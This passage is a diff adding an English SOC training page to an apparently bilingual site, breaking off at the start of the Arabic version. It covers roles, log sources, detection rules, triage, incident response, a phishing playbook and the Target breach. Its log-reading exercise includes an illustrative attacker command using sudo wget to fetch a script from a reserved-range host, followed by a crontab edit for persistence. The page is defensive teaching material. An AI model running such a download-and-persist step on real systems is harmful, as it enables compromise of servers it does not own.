@@ -1,0 +1,899 @@
+    <!-- ===================== TOPIC: SECURITY OPERATIONS (SOC) =====================
+         Same template as fundamentals.html (see assets/topic.js):
+         one article block per language, every <h2 id> becomes a table-of-contents entry.
+         The simulated dashboard and the practice terminal follow the article. -->
+    <div class="topic-wrap" id="topic" data-topic="soc">
+      <div class="container topic-layout">
+        <aside class="topic-aside">
+          <div class="topic-meta">
+            <div><span class="topic-meta-label" data-i18n="topic.level">Level</span><strong data-i18n="topic.intermediate">Intermediate</strong></div>
+            <div><span class="topic-meta-label"><i class="bi bi-clock" aria-hidden="true"></i></span><strong id="topic-read">—</strong></div>
+            <div><span class="topic-meta-label" data-i18n="topic.updated">Updated</span><strong dir="ltr">2026-12</strong></div>
+          </div>
+          <details class="toc" id="toc" open>
+            <summary><i class="bi bi-list-nested" aria-hidden="true"></i> <span data-i18n="topic.onPage">On this page</span></summary>
+            <ol class="toc-list" id="toc-list"></ol>
+          </details>
+        </aside>
+
+        <article class="topic-article" id="topic-article">
+
+          <!-- ============================== ENGLISH ============================== -->
+          <div class="lang-block" data-lang="en" lang="en">
+            <p class="t-lead">A Security Operations Center (SOC) is the team that watches an organisation's systems around the clock, notices when something is wrong, and leads the response. Prevention always fails eventually; the SOC exists to make sure that when it does, the attack is caught in hours instead of months.</p>
+
+            <div class="t-goals">
+              <h3><i class="bi bi-bullseye" aria-hidden="true"></i> After this topic you will be able to</h3>
+              <ul>
+                <li>Explain what a SOC does, its roles and the technology it relies on.</li>
+                <li>Name the key log sources and read basic Windows and Linux security events.</li>
+                <li>Describe how detections are written, using correlation rules, Sigma and MITRE ATT&amp;CK.</li>
+                <li>Triage an alert and classify it as a true or false positive.</li>
+                <li>Follow the incident response lifecycle and a real-world playbook.</li>
+                <li>Investigate a short log extract and decide what to do next.</li>
+              </ul>
+            </div>
+
+            <section class="t-sec">
+              <h2 id="en-what"><span class="t-num">01</span>What is a SOC?</h2>
+              <p>A SOC combines <strong>people</strong>, <strong>processes</strong> and <strong>technology</strong> to do four things continuously: <strong>monitor</strong> the environment, <strong>detect</strong> threats, <strong>investigate</strong> alerts and <strong>respond</strong> to incidents. Many SOCs also hunt for hidden threats and feed what they learn back into better defences.</p>
+              <div class="t-functions">
+                <div><i class="bi bi-eye" aria-hidden="true"></i><strong>Monitor</strong><span>Collect logs and telemetry from everywhere</span></div>
+                <div><i class="bi bi-radar" aria-hidden="true"></i><strong>Detect</strong><span>Rules and analytics raise alerts</span></div>
+                <div><i class="bi bi-search" aria-hidden="true"></i><strong>Investigate</strong><span>Analysts confirm what really happened</span></div>
+                <div><i class="bi bi-fire" aria-hidden="true"></i><strong>Respond</strong><span>Contain, remove and recover</span></div>
+                <div><i class="bi bi-binoculars" aria-hidden="true"></i><strong>Hunt</strong><span>Look for threats no rule caught</span></div>
+                <div><i class="bi bi-arrow-repeat" aria-hidden="true"></i><strong>Improve</strong><span>Tune rules and fix root causes</span></div>
+              </div>
+              <h3>Ways to run a SOC</h3>
+              <div class="t-cards cols-3">
+                <article class="t-card mini"><i class="bi bi-building" aria-hidden="true"></i><h4>In-house SOC</h4><p>The organisation's own team. Deep knowledge of the business, but expensive to staff 24/7.</p></article>
+                <article class="t-card mini"><i class="bi bi-cloud-check" aria-hidden="true"></i><h4>MSSP / MDR</h4><p>An outside provider monitors and responds for many customers. Faster to start, but less context about each one.</p></article>
+                <article class="t-card mini"><i class="bi bi-intersect" aria-hidden="true"></i><h4>Hybrid</h4><p>A provider covers nights and first-level alerts; the internal team handles serious incidents and decisions.</p></article>
+              </div>
+              <div class="t-callout info">
+                <i class="bi bi-info-circle" aria-hidden="true"></i>
+                <div><strong>SOC or NOC?</strong><p>A Network Operations Center keeps systems <em>available and fast</em>. A Security Operations Center keeps them <em>safe</em>. They share tools and often sit side by side, but a slow server is a NOC ticket, while a server talking to a known malicious address is a SOC alert.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-roles"><span class="t-num">02</span>Roles and tiers</h2>
+              <p>Most SOCs organise analysts in tiers, so simple alerts are handled quickly and complex ones reach the most experienced people.</p>
+              <div class="t-cards cols-3">
+                <article class="t-card tone-green">
+                  <span class="t-card-letter" aria-hidden="true">1</span>
+                  <h3>Tier 1: Triage analyst</h3>
+                  <p>Watches the alert queue, checks whether each alert is real, gathers basic context, closes false alarms and escalates real incidents with clear notes.</p>
+                </article>
+                <article class="t-card tone-blue">
+                  <span class="t-card-letter" aria-hidden="true">2</span>
+                  <h3>Tier 2: Incident responder</h3>
+                  <p>Investigates escalated incidents in depth, works out the scope and the root cause, and leads containment and clean-up.</p>
+                </article>
+                <article class="t-card tone-amber">
+                  <span class="t-card-letter" aria-hidden="true">3</span>
+                  <h3>Tier 3: Threat hunter / expert</h3>
+                  <p>Hunts for threats that no alert caught, analyses malware and handles the most serious incidents.</p>
+                </article>
+              </div>
+              <ul class="t-list">
+                <li><strong>Detection engineer</strong>: writes, tests and tunes the detection rules.</li>
+                <li><strong>Threat intelligence analyst</strong>: tracks attacker groups and their methods, and turns that knowledge into detections.</li>
+                <li><strong>SOC manager</strong>: owns staffing, processes and metrics, and reports to leadership.</li>
+              </ul>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-sources"><span class="t-num">03</span>Log sources and telemetry</h2>
+              <p>A SOC can only detect what it can see. Every important system must send its logs to a central place, with <strong>synchronised clocks</strong> (NTP), so events from different machines can be put in the right order.</p>
+              <div class="t-table-wrap">
+                <table class="t-table">
+                  <thead><tr><th scope="col">Source</th><th scope="col">What it tells you</th><th scope="col">Question it answers</th></tr></thead>
+                  <tbody>
+                    <tr><td><strong>Firewall / VPN</strong></td><td>Allowed and blocked connections, remote logins</td><td>Who connected to what, from where?</td></tr>
+                    <tr><td><strong>DNS and web proxy</strong></td><td>Domains looked up and websites visited</td><td>Did anyone visit the phishing site?</td></tr>
+                    <tr><td><strong>EDR</strong></td><td>Processes, files, registry and network activity on each device</td><td>What ran on this laptop, and what started it?</td></tr>
+                    <tr><td><strong>Windows event logs</strong></td><td>Logons, account changes, services, process creation</td><td>Who logged in, and did they create new accounts?</td></tr>
+                    <tr><td><strong>Linux logs</strong></td><td>SSH logins, sudo use, system services</td><td>Was someone guessing SSH passwords?</td></tr>
+                    <tr><td><strong>Cloud and identity</strong></td><td>Sign-ins, MFA results, admin actions in cloud consoles</td><td>Did a login come from an impossible location?</td></tr>
+                    <tr><td><strong>Email gateway</strong></td><td>Senders, attachments, links, verdicts</td><td>Who else received this phishing email?</td></tr>
+                  </tbody>
+                </table>
+              </div>
+              <h3>Windows event IDs every analyst knows</h3>
+              <dl class="t-terms">
+                <div><dt><span class="t-code" dir="ltr">4624</span> / <span class="t-code" dir="ltr">4625</span></dt><dd>A successful logon / a failed logon. Many 4625 events followed by a 4624 for the same account can mean a guessed password.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">4688</span></dt><dd>A new process was created. With command-line logging turned on, it shows exactly what was run.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">4720</span> / <span class="t-code" dir="ltr">4732</span></dt><dd>A user account was created / a member was added to a security group, such as local Administrators.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">4740</span></dt><dd>An account was locked out after too many failed passwords.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">1102</span></dt><dd>The security log was cleared. Attackers do this to hide their tracks, so it is almost always worth an alert.</dd></div>
+              </dl>
+              <div class="t-callout tip">
+                <i class="bi bi-hdd-stack" aria-hidden="true"></i>
+                <div><strong>Keep logs long enough</strong><p>Attackers are often discovered weeks after they got in. If logs are kept for only seven days, the investigation cannot see how it started. Agree retention periods in advance, and protect logs from being changed or deleted.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-tools"><span class="t-num">04</span>The SOC technology stack</h2>
+              <dl class="t-terms">
+                <div><dt><i class="bi bi-database" aria-hidden="true"></i> SIEM</dt><dd>Security Information and Event Management. Collects logs from everywhere, normalises them into common fields, correlates events, raises alerts and lets analysts search. Examples: Splunk, Microsoft Sentinel, Elastic Security, and the open-source Wazuh.</dd></div>
+                <div><dt><i class="bi bi-laptop" aria-hidden="true"></i> EDR / XDR</dt><dd>Endpoint Detection and Response records what happens on each computer and can isolate it from the network with one click. XDR extends this across email, identity and cloud.</dd></div>
+                <div><dt><i class="bi bi-diagram-2" aria-hidden="true"></i> SOAR</dt><dd>Security Orchestration, Automation and Response runs playbooks automatically: enrich an alert, block an address, open a ticket.</dd></div>
+                <div><dt><i class="bi bi-ethernet" aria-hidden="true"></i> NDR / IDS</dt><dd>Network detection watches traffic for attacks and unusual patterns, for example with Suricata or Zeek.</dd></div>
+                <div><dt><i class="bi bi-globe" aria-hidden="true"></i> Threat intelligence</dt><dd>Feeds and platforms (such as the open-source MISP) that share known-bad addresses, domains, file hashes and attacker techniques.</dd></div>
+                <div><dt><i class="bi bi-kanban" aria-hidden="true"></i> Case management</dt><dd>A ticketing system that records every alert, decision and action, so work is not lost between shifts.</dd></div>
+              </dl>
+              <p>The <a class="text-link" href="#soc-dashboard">simulated dashboard</a> at the bottom of this page shows how these tools usually present their data: key numbers, traffic charts and a live event feed.</p>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-detection"><span class="t-num">05</span>How detection works</h2>
+              <div class="t-cards cols-4">
+                <article class="t-card mini"><i class="bi bi-fingerprint" aria-hidden="true"></i><h4>Signature</h4><p>Matches something already known to be bad, such as a malware hash. Precise, but blind to new attacks.</p></article>
+                <article class="t-card mini"><i class="bi bi-speedometer" aria-hidden="true"></i><h4>Threshold</h4><p>Fires when a count is too high, such as 20 failed logins in five minutes.</p></article>
+                <article class="t-card mini"><i class="bi bi-graph-up-arrow" aria-hidden="true"></i><h4>Anomaly</h4><p>Learns what is normal and flags what is not, such as a login at 3 a.m. from a new country.</p></article>
+                <article class="t-card mini"><i class="bi bi-diagram-3" aria-hidden="true"></i><h4>Behaviour (TTP)</h4><p>Looks for attacker techniques, such as Word starting PowerShell. Hardest for attackers to avoid.</p></article>
+              </div>
+              <h3>A correlation rule</h3>
+              <p>Correlation joins several events into one meaningful alert. In plain language:</p>
+              <pre class="t-pre" dir="ltr" aria-label="Example correlation rule"><code><span class="t-pre-c"># Possible password guessing that succeeded</span>
+<span class="t-pre-p">WHEN</span>  5 or more failed logons (4625) for the same account
+      from the same source IP within 5 minutes
+<span class="t-pre-p">AND</span>   a successful logon (4624) for that account from that IP
+      within the next 10 minutes
+<span class="t-pre-p">THEN</span>  alert <span class="t-pre-warn">HIGH</span>: "Brute force followed by successful logon"</code></pre>
+              <h3>Sigma: detection rules that work in any SIEM</h3>
+              <p><strong>Sigma</strong> is an open format for writing detection rules once and converting them for Splunk, Sentinel, Elastic and others. This rule alerts whenever the Windows security log is cleared:</p>
+              <pre class="t-pre" dir="ltr" aria-label="Example Sigma rule"><code>title: Security Event Log Cleared
+status: stable
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 1102
+  condition: selection
+level: <span class="t-pre-warn">high</span></code></pre>
+              <h3>The Pyramid of Pain</h3>
+              <p>Proposed by David Bianco in 2013, the pyramid ranks indicators by how much it hurts attackers when defenders detect them. Blocking a file hash costs the attacker nothing; detecting their <strong>TTPs</strong> (tactics, techniques and procedures) forces them to change how they work.</p>
+              <ol class="t-pyramid">
+                <li><strong>TTPs</strong><span>Tough</span></li>
+                <li><strong>Tools</strong><span>Challenging</span></li>
+                <li><strong>Network / host artefacts</strong><span>Annoying</span></li>
+                <li><strong>Domain names</strong><span>Simple</span></li>
+                <li><strong>IP addresses</strong><span>Easy</span></li>
+                <li><strong>Hash values</strong><span>Trivial</span></li>
+              </ol>
+              <p class="t-caption">Top: hardest for attackers to change. Bottom: easiest.</p>
+              <h3>Mapping to MITRE ATT&amp;CK</h3>
+              <p>SOCs label every detection with an <strong>ATT&amp;CK</strong> technique, for example <span class="t-code" dir="ltr">T1110</span> Brute Force or <span class="t-code" dir="ltr">T1070.001</span> Clear Windows Event Logs. The enterprise matrix groups techniques under 14 tactics, the attacker's goals: Reconnaissance, Resource Development, Initial Access, Execution, Persistence, Privilege Escalation, Defense Evasion, Credential Access, Discovery, Lateral Movement, Collection, Command and Control, Exfiltration and Impact. Mapping shows which stages you can see, and where you are blind.</p>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-triage"><span class="t-num">06</span>Alert triage</h2>
+              <p>Triage decides, quickly and consistently, which alerts matter. A good analyst follows the same steps every time:</p>
+              <ol class="t-flow">
+                <li><span class="t-flow-n">1</span><div><strong>Acknowledge</strong><p>Take ownership of the alert so nobody else duplicates the work.</p></div></li>
+                <li><span class="t-flow-n">2</span><div><strong>Validate</strong><p>Read the raw events. Did the rule fire for the right reason?</p></div></li>
+                <li><span class="t-flow-n">3</span><div><strong>Enrich</strong><p>Add context: who is the user, how important is the device, what does threat intelligence say about the address?</p></div></li>
+                <li><span class="t-flow-n">4</span><div><strong>Scope</strong><p>Search for the same indicator on other devices and accounts.</p></div></li>
+                <li><span class="t-flow-n">5</span><div><strong>Decide</strong><p>Close as benign, or escalate as an incident with a priority.</p></div></li>
+                <li><span class="t-flow-n">6</span><div><strong>Document</strong><p>Write what you checked and why you decided, so the next person can follow.</p></div></li>
+              </ol>
+              <h3>True or false, positive or negative</h3>
+              <div class="t-table-wrap">
+                <table class="t-table t-matrix">
+                  <thead><tr><th scope="col"></th><th scope="col">An attack really happened</th><th scope="col">No attack happened</th></tr></thead>
+                  <tbody>
+                    <tr><th scope="row">Alert fired</th><td class="r-low"><strong>True positive</strong>: the system worked</td><td class="r-med"><strong>False positive</strong>: noise that wastes time</td></tr>
+                    <tr><th scope="row">No alert</th><td class="r-crit"><strong>False negative</strong>: a missed attack, the most dangerous case</td><td class="r-none"><strong>True negative</strong>: normal, quiet</td></tr>
+                  </tbody>
+                </table>
+              </div>
+              <div class="t-callout warn">
+                <i class="bi bi-bell-slash" aria-hidden="true"></i>
+                <div><strong>Alert fatigue</strong><p>When analysts see hundreds of false positives a day, they start to skim, and real attacks slip through. Every false positive is a reason to tune the rule: add exceptions for known-good activity, raise thresholds, or add context so that only meaningful events alert.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-ir"><span class="t-num">07</span>The incident response lifecycle</h2>
+              <p>When an alert is confirmed as an incident, the SOC follows a defined process. The best-known model comes from <strong>NIST SP 800-61</strong>:</p>
+              <ol class="t-flow">
+                <li><span class="t-flow-n">1</span><div><strong>Preparation</strong><p>Plans, contacts, tools, logging and practice exercises, all ready before anything happens.</p></div></li>
+                <li><span class="t-flow-n">2</span><div><strong>Detection and analysis</strong><p>Confirm the incident, understand what happened, how far it reaches and how serious it is.</p></div></li>
+                <li><span class="t-flow-n">3</span><div><strong>Containment, eradication and recovery</strong><p>Stop the spread, remove the attacker and their tools, then restore systems safely.</p></div></li>
+                <li><span class="t-flow-n">4</span><div><strong>Post-incident activity</strong><p>Hold a "lessons learned" review and fix the root cause, so it does not happen again.</p></div></li>
+              </ol>
+              <h3>Common containment actions</h3>
+              <ul class="t-list">
+                <li>Isolate the infected device from the network with the EDR tool, while keeping it powered on.</li>
+                <li>Disable the compromised account, reset its password and revoke active sessions and tokens.</li>
+                <li>Block the attacker's IP addresses, domains and file hashes at the firewall, proxy and EDR.</li>
+                <li>Pull back phishing emails from every mailbox that received them.</li>
+              </ul>
+              <div class="t-callout danger">
+                <i class="bi bi-camera" aria-hidden="true"></i>
+                <div><strong>Preserve evidence before you clean</strong><p>Wiping or rebooting a machine destroys memory and temporary files that show what the attacker did. Collect the most volatile evidence first (memory, network connections, running processes), then disk images and logs, as recommended in RFC 3227. Record who handled each piece of evidence and when: this is the <strong>chain of custody</strong>.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-playbook"><span class="t-num">08</span>A playbook in action: a reported phishing email</h2>
+              <p>A <strong>playbook</strong> is a step-by-step guide for one type of incident, so every analyst responds the same way, and parts of it can be automated with SOAR. Here is a typical one:</p>
+              <ol class="t-flow">
+                <li><span class="t-flow-n">1</span><div><strong>Analyse the email</strong><p>Check the real sender, the Reply-To address and the SPF, DKIM and DMARC results in the headers.</p></div></li>
+                <li><span class="t-flow-n">2</span><div><strong>Check links and files</strong><p>Look them up in threat intelligence and open them only in a sandbox, never on your own computer.</p></div></li>
+                <li><span class="t-flow-n">3</span><div><strong>Find every recipient</strong><p>Search the email gateway for the same sender, subject or link.</p></div></li>
+                <li><span class="t-flow-n">4</span><div><strong>Remove and block</strong><p>Delete the email from all mailboxes and block the sender, domain and URL.</p></div></li>
+                <li><span class="t-flow-n">5</span><div><strong>Find who clicked</strong><p>Search proxy and DNS logs. Anyone who entered a password gets a reset and their sessions revoked.</p></div></li>
+                <li><span class="t-flow-n">6</span><div><strong>Close the loop</strong><p>Thank the reporter, warn staff if needed, and record everything in the case.</p></div></li>
+              </ol>
+              <div class="t-callout tip">
+                <i class="bi bi-hand-thumbs-up" aria-hidden="true"></i>
+                <div><strong>Reward reporting</strong><p>Users who report suspicious emails are a SOC's best sensors. Thank them every time, even for false alarms, or they will stop reporting. Practise spotting phishing in the <a class="text-link" href="security-lab.html?tab=phish">Phishing Detective</a> game.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-logs"><span class="t-num">09</span>Investigation practice: read the log</h2>
+              <p>This extract comes from the authentication log of a Linux web server. Read it before reading the analysis below.</p>
+              <pre class="t-pre" dir="ltr" aria-label="Linux authentication log extract"><code>Dec  1 03:12:07 web01 sshd[2211]: <span class="t-pre-warn">Failed password</span> for invalid user admin from 203.0.113.45 port 51122 ssh2
+Dec  1 03:12:09 web01 sshd[2213]: <span class="t-pre-warn">Failed password</span> for invalid user test from 203.0.113.45 port 51130 ssh2
+Dec  1 03:12:11 web01 sshd[2215]: <span class="t-pre-warn">Failed password</span> for root from 203.0.113.45 port 51138 ssh2
+<span class="t-pre-c">... 412 more failed attempts from 203.0.113.45 ...</span>
+Dec  1 03:26:44 web01 sshd[2990]: <span class="t-pre-ok">Accepted password</span> for deploy from 203.0.113.45 port 52011 ssh2
+Dec  1 03:27:02 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.7/x.sh
+Dec  1 03:27:15 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -e</code></pre>
+              <p class="t-caption">Illustrative log. All addresses are reserved documentation addresses.</p>
+              <h3>Analysis</h3>
+              <ol class="t-timeline">
+                <li><span class="t-when">03:12 to 03:26</span><p>One address tries hundreds of user names and passwords over SSH: a <strong>brute-force</strong> attack (ATT&amp;CK T1110).</p></li>
+                <li><span class="t-when">03:26:44</span><p>The password for the account <strong>deploy</strong> is guessed. The attack has <strong>succeeded</strong>: this is now a true positive.</p></li>
+                <li><span class="t-when">03:27:02</span><p>The attacker uses sudo to download a script as root from another server: they now have full control.</p></li>
+                <li><span class="t-when">03:27:15</span><p>They edit root's scheduled tasks: probably <strong>persistence</strong>, so the script runs again after a reboot.</p></li>
+              </ol>
+              <div class="t-callout danger">
+                <i class="bi bi-exclamation-octagon" aria-hidden="true"></i>
+                <div><strong>Verdict: critical incident. What now?</strong><p>Isolate web01 and preserve its memory and disk. Disable the deploy account. Block 203.0.113.45 and 198.51.100.7. Collect x.sh and the cron entries for analysis. Search every other server for logins from the same addresses. Then fix the root cause: key-only SSH logins, no password authentication, MFA for administrators, rate limiting such as fail2ban, and no SSH open to the whole internet.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-hunting"><span class="t-num">10</span>Threat hunting and SOC metrics</h2>
+              <p><strong>Threat hunting</strong> assumes an attacker may already be inside without having triggered any alert, and goes looking. A hunt starts from a <strong>hypothesis</strong>, for example: "If attackers used PowerShell to download tools, we would see powershell.exe with an encoded command connecting to the internet." The hunter searches for that, investigates what turns up, and turns useful findings into new detection rules.</p>
+              <h3>Measuring a SOC</h3>
+              <div class="t-table-wrap">
+                <table class="t-table">
+                  <thead><tr><th scope="col">Metric</th><th scope="col">Meaning</th><th scope="col">Goal</th></tr></thead>
+                  <tbody>
+                    <tr><td><strong>MTTD</strong></td><td>Mean time to detect: from the start of an attack to its detection</td><td>Lower</td></tr>
+                    <tr><td><strong>MTTR</strong></td><td>Mean time to respond: from detection to containment</td><td>Lower</td></tr>
+                    <tr><td><strong>Dwell time</strong></td><td>How long attackers stay inside before they are found</td><td>Lower</td></tr>
+                    <tr><td><strong>False positive rate</strong></td><td>Share of alerts that turn out to be harmless</td><td>Lower, without missing real attacks</td></tr>
+                    <tr><td><strong>ATT&amp;CK coverage</strong></td><td>How many relevant techniques you can detect</td><td>Higher</td></tr>
+                  </tbody>
+                </table>
+              </div>
+              <div class="t-callout info">
+                <i class="bi bi-hourglass-split" aria-hidden="true"></i>
+                <div><strong>Dwell time is falling</strong><p>Mandiant's M-Trends reports measured a global median dwell time of 416 days in 2011. By 2023 it had fallen to 10 days, largely thanks to better detection and more ransomware, which announces itself. Ten days is still plenty of time to steal data.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-case"><span class="t-num">11</span>Case study: the Target breach (2013)</h2>
+              <p>The breach of the US retailer Target is the classic example of a SOC that received the right alert and did not act on it.</p>
+              <ol class="t-timeline">
+                <li><span class="t-when">September 2013</span><p>Attackers steal network login details from Fazio Mechanical, a heating and air-conditioning contractor that had access to Target's vendor systems.</p></li>
+                <li><span class="t-when">November 2013</span><p>From the vendor access they move into Target's network and install card-stealing malware on point-of-sale terminals in its stores.</p></li>
+                <li><span class="t-when">Late November 2013</span><p>Target's malware detection system raises alerts, which its monitoring team in Bangalore passes to the security team in Minneapolis. No action is taken, and the tool's automatic blocking feature had been switched off.</p></li>
+                <li><span class="t-when">12–15 December 2013</span><p>The US Department of Justice warns Target. The malware is removed, but data from about 40 million payment cards and personal information on about 70 million customers has already been stolen.</p></li>
+                <li><span class="t-when">2014–2017</span><p>The chief information officer and the chief executive resign in 2014. In 2017 Target agrees an 18.5-million-dollar settlement with 47 US states and the District of Columbia.</p></li>
+              </ol>
+              <div class="t-callout info">
+                <i class="bi bi-lightbulb" aria-hidden="true"></i>
+                <div><strong>Lessons for SOC teams</strong><p>An alert without an owner is worthless: every alert needs a clear person, process and deadline. Too much noise hides real attacks, so tuning is part of the job. Third-party access must be limited and segmented. And where it is safe, automatic containment buys time that people cannot.</p></div>
+              </div>
+            </section>
+
+            <details class="t-deep">
+              <summary><i class="bi bi-layers-half" aria-hidden="true"></i> Go deeper: advanced notes <span class="t-deep-badge">Optional</span></summary>
+              <div class="t-deep-body">
+                <h3>1. Detection as code</h3>
+                <p>Mature SOCs treat detection rules like software: written in Sigma or the SIEM's query language (SPL in Splunk, KQL in Sentinel), kept in version control, reviewed by a colleague, and tested by safely simulating the attack technique, for example with the open-source Atomic Red Team tests.</p>
+                <h3>2. Baselines and UEBA</h3>
+                <p>User and Entity Behaviour Analytics learns what is normal for each user and device, such as working hours, usual locations and data volumes, and scores deviations. It catches insiders and stolen accounts that no signature describes, but needs careful tuning to avoid noise.</p>
+                <h3>3. NIST SP 800-61 Revision 3</h3>
+                <p>The 2025 revision of NIST's incident response guide describes incident response as part of overall risk management and organises its recommendations around the six functions of the NIST Cybersecurity Framework 2.0: Govern, Identify, Protect, Detect, Respond and Recover. The four-phase lifecycle above remains a clear way to learn the process.</p>
+              </div>
+            </details>
+
+            <section class="t-sec">
+              <h2 id="en-career"><span class="t-num">12</span>Becoming a SOC analyst</h2>
+              <p>The SOC is one of the most common entry points into cybersecurity. A typical path is Tier 1 analyst, then incident responder, then threat hunter, detection engineer or SOC lead.</p>
+              <ul class="t-list">
+                <li><strong>Skills</strong>: networking (see the <a class="text-link" href="network-lab.html">Network Lab</a>), Windows and Linux logs, a SIEM query language, basic scripting, and clear writing.</li>
+                <li><strong>Certifications</strong>: CompTIA Security+ and CySA+, Security Blue Team's BTL1, GIAC GCIH, and vendor credentials such as Microsoft SC-200 or Splunk Core Certified User.</li>
+                <li><strong>Practice</strong>: TryHackMe's SOC paths, LetsDefend, CyberDefenders, Blue Team Labs Online, and Splunk's free "Boss of the SOC" datasets.</li>
+              </ul>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-summary"><span class="t-num">13</span>Key takeaways</h2>
+              <ul class="t-takeaways">
+                <li>A SOC monitors, detects, investigates and responds, around the clock.</li>
+                <li>You can only detect what you log: collect the right sources, sync clocks and keep logs long enough.</li>
+                <li>SIEM collects and correlates, EDR sees and isolates devices, SOAR automates playbooks.</li>
+                <li>Detect behaviour (TTPs), not only hashes and IP addresses that attackers change easily.</li>
+                <li>Triage consistently, document every decision, and tune rules to fight alert fatigue.</li>
+                <li>Respond in order: prepare, detect and analyse, contain and recover, then learn.</li>
+              </ul>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-quiz"><span class="t-num">14</span>Check yourself</h2>
+              <div class="t-quiz">
+                <div class="t-q" data-answer="0">
+                  <p class="t-q-text">1. Who normally reviews new alerts first and decides whether to escalate them?</p>
+                  <div class="t-q-options"><button type="button">The Tier 1 triage analyst</button><button type="button">The Tier 3 threat hunter</button><button type="button">The SOC manager</button><button type="button">The red team</button></div>
+                  <p class="t-q-explain" hidden>Tier 1 analysts work the alert queue: they validate, add context, close false alarms and escalate real incidents.</p>
+                </div>
+                <div class="t-q" data-answer="2">
+                  <p class="t-q-text">2. An alert fired, but the investigation shows it was a normal administrator task. What is it?</p>
+                  <div class="t-q-options"><button type="button">True positive</button><button type="button">True negative</button><button type="button">False positive</button><button type="button">False negative</button></div>
+                  <p class="t-q-explain" hidden>An alert that fires for harmless activity is a false positive. Repeated ones are a sign the rule needs tuning.</p>
+                </div>
+                <div class="t-q" data-answer="1">
+                  <p class="t-q-text">3. What does Windows security event ID 4625 record?</p>
+                  <div class="t-q-options"><button type="button">A successful logon</button><button type="button">A failed logon</button><button type="button">The security log being cleared</button><button type="button">A new process being created</button></div>
+                  <p class="t-q-explain" hidden>4625 is a failed logon; 4624 is a successful one. Many 4625s followed by a 4624 can mean a guessed password.</p>
+                </div>
+                <div class="t-q" data-answer="3">
+                  <p class="t-q-text">4. According to the Pyramid of Pain, detecting which indicator hurts attackers the most?</p>
+                  <div class="t-q-options"><button type="button">File hash values</button><button type="button">IP addresses</button><button type="button">Domain names</button><button type="button">TTPs</button></div>
+                  <p class="t-q-explain" hidden>Hashes, addresses and domains are cheap to change. Tactics, techniques and procedures are how attackers work, so detecting them forces real effort.</p>
+                </div>
+                <div class="t-q" data-answer="1">
+                  <p class="t-q-text">5. In the NIST lifecycle, what comes right after "detection and analysis"?</p>
+                  <div class="t-q-options"><button type="button">Preparation</button><button type="button">Containment, eradication and recovery</button><button type="button">Post-incident activity</button><button type="button">Penetration testing</button></div>
+                  <p class="t-q-explain" hidden>Once an incident is confirmed and understood, the team contains it, removes the attacker and recovers, then reviews lessons learned.</p>
+                </div>
+                <p class="t-quiz-score" aria-live="polite"></p>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="en-refs"><span class="t-num">15</span>Trusted sources</h2>
+              <ul class="t-refs">
+                <li><a href="https://csrc.nist.gov/pubs/sp/800/61/r2/final" target="_blank" rel="noopener noreferrer">NIST SP 800-61 Rev. 2: Computer Security Incident Handling Guide</a></li>
+                <li><a href="https://csrc.nist.gov/pubs/sp/800/61/r3/final" target="_blank" rel="noopener noreferrer">NIST SP 800-61 Rev. 3: Incident Response Recommendations (2025)</a></li>
+                <li><a href="https://csrc.nist.gov/pubs/sp/800/92/final" target="_blank" rel="noopener noreferrer">NIST SP 800-92: Guide to Computer Security Log Management</a></li>
+                <li><a href="https://www.rfc-editor.org/rfc/rfc3227" target="_blank" rel="noopener noreferrer">RFC 3227: Guidelines for Evidence Collection and Archiving</a></li>
+                <li><a href="https://attack.mitre.org/" target="_blank" rel="noopener noreferrer">MITRE ATT&amp;CK</a></li>
+                <li><a href="https://github.com/SigmaHQ/sigma" target="_blank" rel="noopener noreferrer">SigmaHQ: Sigma detection rules</a></li>
+                <li><a href="https://detect-respond.blogspot.com/2013/03/the-pyramid-of-pain.html" target="_blank" rel="noopener noreferrer">David Bianco: The Pyramid of Pain</a></li>
+                <li><a href="https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4625" target="_blank" rel="noopener noreferrer">Microsoft Learn: Event 4625, an account failed to log on</a></li>
+                <li><a href="https://documentation.wazuh.com/" target="_blank" rel="noopener noreferrer">Wazuh documentation (open-source SIEM and XDR)</a></li>
+                <li><a href="https://www.misp-project.org/" target="_blank" rel="noopener noreferrer">MISP threat intelligence platform</a></li>
+              </ul>
+            </section>
+          </div>
+
+          <!-- ============================== العربية ============================== -->
+          <div class="lang-block" data-lang="ar" lang="ar" dir="rtl">
+            <p class="t-lead">مركز العمليات الأمنية <bdi class="t-en">(SOC)</bdi> هو الفريق الذي يراقب أنظمة المؤسسة على مدار الساعة، ويلاحظ عندما يحدث خطأ ما، ويقود الاستجابة. فالوقاية تفشل في النهاية دائماً، ووظيفة المركز أن يضمن عندها اكتشاف الهجوم خلال ساعات بدلاً من أشهر.</p>
+
+            <div class="t-goals">
+              <h3><i class="bi bi-bullseye" aria-hidden="true"></i> بعد هذا الموضوع ستكون قادراً على</h3>
+              <ul>
+                <li>شرح ما يقوم به مركز العمليات الأمنية، وأدواره، والتقنيات التي يعتمد عليها.</li>
+                <li>تسمية أهم مصادر السجلات، وقراءة أحداث الأمان الأساسية في ويندوز ولينكس.</li>
+                <li>وصف كيفية كتابة قواعد الكشف باستخدام قواعد الربط و Sigma و MITRE ATT&amp;CK.</li>
